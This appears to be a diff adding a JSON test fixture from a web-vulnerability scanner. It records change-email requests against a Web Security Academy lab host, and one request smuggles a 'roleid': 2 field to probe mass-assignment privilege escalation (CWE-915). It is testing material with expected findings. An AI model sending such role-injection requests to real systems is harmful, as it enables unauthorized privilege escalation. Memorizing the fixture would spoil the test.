@@ -1,0 +1,115 @@
+{
+ "key": "vac-role-in-profile",
+ "family": "vertical_access_control",
+ "captured_at": "2026-12-14T21:17:44+0700",
+ "ca": [
+  {
+   "id": "doi_email_kem_roleid",
+   "loai": "tx",
+   "mong_doi": [
+    "Role attribute accepted in account update (mass assignment)"
+   ],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0ace001a03a599b38064cbae00dc009b.web-security-academy.net/my-account/change-email",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "39",
+       "Content-Type": "application/json",
+       "Host": "0ace001a03a599b38064cbae00dc009b.web-security-academy.net"
+      },
+      "body": "{\"email\": \"b@example.com\", \"roleid\": 2}"
+     },
+     "response": {
+      "status_code": 302,
+      "length": 117,
+      "location": "/my-account"
+     }
+    }
+   ],
+   "findings": [
+    {
+     "weakness": "Role attribute accepted in account update (mass assignment)",
+     "cwe": "CWE-915",
+     "severity": "medium",
+     "confidence": 0.4
+    }
+   ]
+  },
+  {
+   "id": "doi_email_thuong",
+   "loai": "tx",
+   "mong_doi": [
+    "Role attribute returned by account update (mass assignment candidate)"
+   ],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0ace001a03a599b38064cbae00dc009b.web-security-academy.net/my-account/change-email",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "26",
+       "Content-Type": "application/json",
+       "Host": "0ace001a03a599b38064cbae00dc009b.web-security-academy.net"
+      },
+      "body": "{\"email\": \"a@example.com\"}"
+     },
+     "response": {
+      "status_code": 302,
+      "length": 117,
+      "location": "/my-account"
+     }
+    }
+   ],
+   "findings": [
+    {
+     "weakness": "Role attribute returned by account update (mass assignment candidate)",
+     "cwe": "CWE-915",
+     "severity": "low",
+     "confidence": 0.4
+    }
+   ]
+  },
+  {
+   "id": "trang_chu_truoc_dang_nhap",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0ace001a03a599b38064cbae00dc009b.web-security-academy.net/",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Host": "0ace001a03a599b38064cbae00dc009b.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 10710,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  }
+ ]
+}
